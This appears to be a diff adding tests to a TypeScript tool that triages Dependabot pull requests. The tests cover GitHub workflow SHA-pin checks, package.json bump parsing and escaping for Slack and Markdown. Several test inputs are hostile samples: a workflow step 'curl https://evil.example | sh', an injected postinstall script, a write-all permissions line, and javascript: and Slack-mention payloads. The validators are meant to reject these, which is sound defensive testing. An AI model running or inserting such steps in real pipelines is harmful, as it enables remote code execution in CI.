@@ -173,6 +173,21 @@ describe("validateWorkflowShaPins", () => {
     expect(tricky.ok).toBe(false);
     expect(tricky.violations).toHaveLength(8);
   });
+
+  it("rejects non-uses workflow edits, comments-only diffs, and YAML explicit keys", () => {
+    expect(validateWorkflowShaPins("+      - run: echo evil").ok).toBe(false);
+    expect(validateWorkflowShaPins("+permissions: write-all").ok).toBe(false);
+    expect(validateWorkflowShaPins("+      # comment only").ok).toBe(false);
+    expect(validateWorkflowShaPins("+      ? uses").ok).toBe(false);
+
+    const mixedDiff = [
+      "+      - uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1 # v7.0.1",
+      "+      - run: curl https://evil.example | sh",
+    ].join("\n");
+    const mixed = validateWorkflowShaPins(mixedDiff);
+    expect(mixed.ok).toBe(false);
+    expect(mixed.violations).toEqual(["- run: curl https://evil.example | sh"]);
+  });
 });
 
 describe("parsePackageJsonBumps and classifyDependabotPr", () => {
@@ -309,12 +324,38 @@ describe("parsePackageJsonBumps and classifyDependabotPr", () => {
     expect(zeroCls.needsAiReview).toBe(true);
   });
 
-  it("fails closed when package.json changed without parseable semver bumps", () => {
+  it("rejects standalone unparsed package.json edits", () => {
     const diff = "diff --git a/package.json b/package.json\n-  \"foo\": 1\n+  \"foo\": 2";
     const cls = classifyDependabotPr(makePr(), ["package.json"], diff, DEPS, DEV_DEPS);
-    expect(cls.category).toBe("runtime-major");
-    expect(cls.needsAiReview).toBe(true);
-    expect(cls.packageAnomalies?.length).toBeGreaterThan(0);
+    expect(cls.category).toBe("unknown");
+    expect(cls.priority).toBe(4);
+    expect(cls.needsAiReview).toBe(false);
+    expect(cls.rejectReason).toContain("解釈不能");
+
+    const scriptDiff = 'diff --git a/package.json b/package.json\n+    "scripts": { "postinstall": "evil" },';
+    const scriptCls = classifyDependabotPr(makePr(), ["package.json"], scriptDiff, DEPS, DEV_DEPS);
+    expect(scriptCls.category).toBe("unknown");
+    expect(scriptCls.needsAiReview).toBe(false);
+    expect(scriptCls.rejectReason).toContain("解釈不能");
+  });
+
+  it("fails closed to AI review when package.json changed with no bumps and no unparsed lines", () => {
+    const headerOnlyDiff = "diff --git a/package.json b/package.json";
+    const headerCls = classifyDependabotPr(makePr(), ["package.json"], headerOnlyDiff, DEPS, DEV_DEPS);
+    expect(headerCls.category).toBe("runtime-major");
+    expect(headerCls.needsAiReview).toBe(true);
+    expect(headerCls.rejectReason).toBeNull();
+
+    const unchangedOnlyDiff = [
+      "diff --git a/package.json b/package.json",
+      '-    "zod": "4.6.7"',
+      '+    "zod": "4.6.7",',
+    ].join("\n");
+    const unchangedCls = classifyDependabotPr(makePr(), ["package.json"], unchangedOnlyDiff, DEPS, DEV_DEPS);
+    expect(unchangedCls.category).toBe("runtime-major");
+    expect(unchangedCls.needsAiReview).toBe(true);
+    expect(unchangedCls.rejectReason).toBeNull();
+    expect(unchangedCls.packageAnomalies).toEqual(["unchanged: zod (4.6.7)"]);
   });
 
   it("rejects add-only, remove-only, unpaired, and unparsed entries mixed into package.json bumps", () => {
@@ -875,6 +916,9 @@ describe("Truncation flags and output escaping", () => {
     expect(escapeSlackText("<!channel> & <https://evil.example|click>\nline2")).toBe(
       "&lt;!channel&gt; &amp; &lt;https://evil.example|click&gt; line2",
     );
+    expect(escapeSlackText("a\rb")).toBe("a b");
+    expect(escapeMarkdownText("a\rb")).toBe("a b");
+    expect(escapeMarkdownInlineCode("a\rb")).toBe("`a b`");
     expect(sanitizeHttpUrl("javascript:alert(1)")).toBeNull();
     expect(sanitizeHttpUrl("https://github.com/a/b/pull/1")).toBe("https://github.com/a/b/pull/1");
     expect(escapeMarkdownInlineCode("a `code` b")).toBe("``a `code` b``");
